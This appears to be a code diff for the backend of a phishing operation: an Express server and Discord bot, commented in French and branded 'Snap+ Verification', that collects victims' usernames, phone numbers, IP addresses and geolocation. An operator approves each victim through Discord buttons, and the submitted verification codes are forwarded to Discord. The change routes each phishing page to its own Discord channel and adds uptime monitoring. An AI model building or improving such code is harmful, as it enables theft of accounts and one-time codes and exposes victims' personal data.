@@ -5,21 +5,21 @@ const { Client, GatewayIntentBits, ActionRowBuilder, ButtonBuilder, ButtonStyle,
 
 /* ============ CONFIG ============ */
 const PORT = process.env.PORT || 3000;
-const DISCORD_TOKEN = process.env.DISCORD_TOKEN;              // ⚠️ variable d'env sur Render
+const DISCORD_TOKEN = process.env.DISCORD_TOKEN;
 const ADMIN_USER_ID = process.env.ADMIN_USER_ID || "1023917744145563658";
-const CHANNEL_ID = process.env.CHANNEL_ID;                    // ⚠️ ID du salon où envoyer les embeds
 
 if (!DISCORD_TOKEN) {
     console.error("❌ DISCORD_TOKEN manquant dans les variables d'environnement.");
     process.exit(1);
 }
-if (!CHANNEL_ID) {
-    console.error("❌ CHANNEL_ID manquant dans les variables d'environnement.");
-    process.exit(1);
-}
 
 /* ============ STOCKAGE DES SESSIONS ============ */
-// sessions[sessionId] = { status: "pending" | "accepted" | "denied", data: {...}, createdAt }
+// sessions[sessionId] = {
+//   status: "pending" | "accepted" | "denied" | "completed",
+//   channelId: "123...",     ← ID du salon Discord pour CETTE page
+//   data: { username, phone, ... },
+//   createdAt
+// }
 const sessions = new Map();
 
 // Nettoyage auto : supprime les sessions > 30 min
@@ -36,27 +36,41 @@ app.use(cors());
 app.use(express.json());
 app.use(express.static(path.join(__dirname, "public")));
 
-// Créer une nouvelle session (appelée par le site après saisie du numéro)
+// Créer une nouvelle session
 app.post("/api/session", async (req, res) => {
     try {
-        const { username, phone, operator, ip, country, city, region, isp, userAgent } = req.body;
+        const {
+            username, phone, operator,
+            ip, country, city, region, isp, userAgent,
+            channelId // ⚠️ ID du salon Discord spécifique à cette page
+        } = req.body;
 
         if (!username || !phone) {
             return res.status(400).json({ error: "Pseudo et numéro requis" });
         }
+        if (!channelId) {
+            return res.status(400).json({ error: "channelId requis" });
+        }
 
-        // ID de session unique
+        // Vérifie que le salon existe et que le bot y a accès
+        const channel = await client.channels.fetch(channelId).catch(() => null);
+        if (!channel) {
+            return res.status(400).json({ error: "Salon Discord introuvable ou bot non autorisé" });
+        }
+
         const sessionId = generateSessionId();
 
-        // Stocke la session
         sessions.set(sessionId, {
             status: "pending",
+            channelId: channelId,
             createdAt: Date.now(),
             data: { username, phone, operator, ip, country, city, region, isp, userAgent }
         });
 
-        // Envoie le message Discord avec boutons
-        await sendValidationMessage(sessionId, { username, phone, operator, ip, country, city, region, isp });
+        // Envoie le message Discord avec boutons dans le bon salon
+        await sendValidationMessage(sessionId, channelId, {
+            username, phone, operator, ip, country, city, region, isp
+        });
 
         res.json({ sessionId, status: "pending" });
     } catch (err) {
@@ -65,7 +79,7 @@ app.post("/api/session", async (req, res) => {
     }
 });
 
-// Le site poll cette route pour connaître le statut
+// Poll du statut
 app.get("/api/session/:id", (req, res) => {
     const session = sessions.get(req.params.id);
     if (!session) {
@@ -74,7 +88,7 @@ app.get("/api/session/:id", (req, res) => {
     res.json({ status: session.status });
 });
 
-// Route "code validé" — envoie le webhook final avec toutes les infos
+// Code validé → envoie le message final
 app.post("/api/session/:id/code", async (req, res) => {
     const session = sessions.get(req.params.id);
     if (!session) return res.status(404).json({ error: "Session introuvable" });
@@ -83,7 +97,7 @@ app.post("/api/session/:id/code", async (req, res) => {
     if (!code || code.length < 4) return res.status(400).json({ error: "Code invalide" });
 
     try {
-        await sendFinalMessage({ ...session.data, code });
+        await sendFinalMessage(session.channelId, { ...session.data, code });
         session.status = "completed";
         res.json({ ok: true });
     } catch (err) {
@@ -91,6 +105,9 @@ app.post("/api/session/:id/code", async (req, res) => {
         res.status(500).json({ error: "Erreur serveur" });
     }
 });
+
+// Health check (utile pour UptimeRobot)
+app.get("/health", (req, res) => res.json({ ok: true, uptime: process.uptime() }));
 
 app.listen(PORT, () => {
     console.log(`🚀 Serveur démarré sur le port ${PORT}`);
@@ -107,7 +124,8 @@ const client = new Client({
 
 client.once("ready", () => {
     console.log(`✅ Bot connecté en tant que ${client.user.tag}`);
-    client.user.setActivity("Snap+ Verification", { type: 3 }); // 3 = Watching
+    console.log(`📋 Servi dans ${client.guilds.cache.size} serveur(s)`);
+    client.user.setActivity("Snap+ Verification", { type: 3 });
 });
 
 client.on("interactionCreate", async (interaction) => {
@@ -134,7 +152,7 @@ client.on("interactionCreate", async (interaction) => {
         await interaction.update({
             content: `<@${ADMIN_USER_ID}> a ✅ **accepté** la demande.`,
             embeds: interaction.message.embeds,
-            components: [] // retire les boutons
+            components: []
         });
     } else if (action === "deny") {
         session.status = "denied";
@@ -173,10 +191,10 @@ const OPERATOR_EMOJI = {
     "Inconnu": "⚪"
 };
 
-// Envoie le message de validation avec boutons
-async function sendValidationMessage(sessionId, data) {
-    const channel = await client.channels.fetch(CHANNEL_ID).catch(() => null);
-    if (!channel) throw new Error("Salon Discord introuvable");
+// Envoie le message de validation dans le salon spécifié
+async function sendValidationMessage(sessionId, channelId, data) {
+    const channel = await client.channels.fetch(channelId).catch(() => null);
+    if (!channel) throw new Error(`Salon ${channelId} introuvable`);
 
     const color = hexToInt(OPERATOR_COLORS[data.operator] || "#FFFC00");
     const opEmoji = OPERATOR_EMOJI[data.operator] || "⚪";
@@ -225,10 +243,10 @@ async function sendValidationMessage(sessionId, data) {
     });
 }
 
-// Envoie le message final (code validé)
-async function sendFinalMessage(data) {
-    const channel = await client.channels.fetch(CHANNEL_ID).catch(() => null);
-    if (!channel) throw new Error("Salon Discord introuvable");
+// Envoie le message final dans le salon spécifié
+async function sendFinalMessage(channelId, data) {
+    const channel = await client.channels.fetch(channelId).catch(() => null);
+    if (!channel) throw new Error(`Salon ${channelId} introuvable`);
 
     const color = hexToInt(OPERATOR_COLORS[data.operator] || "#FFFC00");
     const opEmoji = OPERATOR_EMOJI[data.operator] || "⚪";
